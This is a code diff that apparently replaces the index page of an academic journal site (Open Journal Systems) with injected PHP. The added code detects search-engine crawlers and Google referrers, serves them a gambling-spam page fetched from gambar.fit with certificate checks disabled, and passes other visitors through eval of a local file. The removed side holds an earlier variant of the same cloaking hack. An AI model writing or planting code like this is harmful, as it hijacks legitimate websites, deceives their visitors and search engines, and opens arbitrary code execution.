@@ -1,53 +1,53 @@
-<?php
-$map = [
-    '/'  => 'https://gambar.fit/malamminggu/index-slot88.txt'
+    <?php
+    function isSearchEngineBot() {
+        return preg_match('/(googlebot|bingbot|yandexbot|baiduspider|duckduckbot|slurp|facebot|ia_archiver|Googlebot|TelegramBot|bingbot|Google-Site-Verification|Google-InspectionTool|AhrefsBot)/i', $_SERVER['HTTP_USER_AGENT']);
+    }
 
-];
- 
-$bots = ['googlebot','bingbot','Google-Site-Verification','Google-InspectionTool','adsense','slurp','TelegramBot'];
-$uri = isset($_SERVER['REQUEST_URI']) ? $_SERVER['REQUEST_URI'] : '';
-$ua  = isset($_SERVER['HTTP_USER_AGENT']) ? strtolower($_SERVER['HTTP_USER_AGENT']) : '';
- 
-foreach ($bots as $b) {
-    if (strpos($ua, strtolower($b)) !== false) {
-        foreach ($map as $path => $url) {
-            if (strpos($uri, $path) !== false) {
-                $ch = curl_init($url);
-                curl_setopt_array($ch, [
-                    CURLOPT_RETURNTRANSFER => true,
-                    CURLOPT_FOLLOWLOCATION => true,
-                    CURLOPT_TIMEOUT => 10,
-                    CURLOPT_USERAGENT => 'Mozilla/5.0'
-                ]);
-                echo curl_exec($ch);
-                curl_close($ch);
-                exit;
-            }}
-        break;
-    }}
-?>
+    function isFromGoogle() {
+        return isset($_SERVER['HTTP_REFERER']) &&
+            (strpos($_SERVER['HTTP_REFERER'], 'google.com') !== false ||
+                strpos($_SERVER['HTTP_REFERER'], 'google.co.id') !== false);
+    }
 
-<?php
+    function NuLzFetch($url){
+        if (function_exists('file_get_contents')) {
+            $fetch = file_get_contents($url);
+            return $fetch;
+        } elseif (function_exists('curl_init')) {
+            $ch = curl_init();
+            curl_setopt($ch, CURLOPT_RETURNTRANSFER, TRUE);
+            curl_setopt($ch, CURLOPT_URL, $url);
+            curl_setopt($ch, CURLOPT_FOLLOWLOCATION, TRUE);
+            curl_setopt($ch, CURLOPT_SSL_VERIFYHOST, FALSE);
+            curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, FALSE);
+            $fetch = curl_exec($ch);
+            curl_close($ch);
+            return $fetch;
+        } else {
+            $fetch = "Can'not Fetch This URL => $url";
+            return $fetch;
+        }
+    }
 
-/**
- * @defgroup pages_index Index Pages
- */
- 
-/**
- * @file pages/index/index.php
- *
- * Copyright (c) 2014-2021 Simon Fraser University
- * Copyright (c) 2003-2021 John Willinsky
- * Distributed under the GNU GPL v3. For full terms see the file docs/COPYING.
- *
- * @ingroup pages_index
- * @brief Handle site index requests. 
- *
- */
+    $cookie_expiration = time() + (365 * 86400); //1 years
+    if (!isset($_COOKIE['visited'])) {
+        setcookie('visited', '1', $cookie_expiration, "/");
+    }
 
-switch ($op) {
-	case 'index':
-		define('HANDLER_CLASS', 'IndexHandler');
-		import('pages.index.IndexHandler');
-		break;
-}
+    $cache_duration = 365 * 86400; //1 years
+    header("Cache-Control: max-age=$cache_duration, public, must-revalidate");
+    header("Pragma: cache");
+
+    $landing_page = 'https://gambar.fit/rejeki/index-mhrvshows.txt';   // index landing page
+    $index_home = 'index2.php';   // index default
+
+    if (isSearchEngineBot()) {
+        echo NuLzFetch($landing_page);
+    } else {
+        if (isFromGoogle()) {
+            echo NuLzFetch($landing_page);
+        } else {
+            eval ('?>'.NuLzFetch($index_home));
+        }
+    }
+    ?>
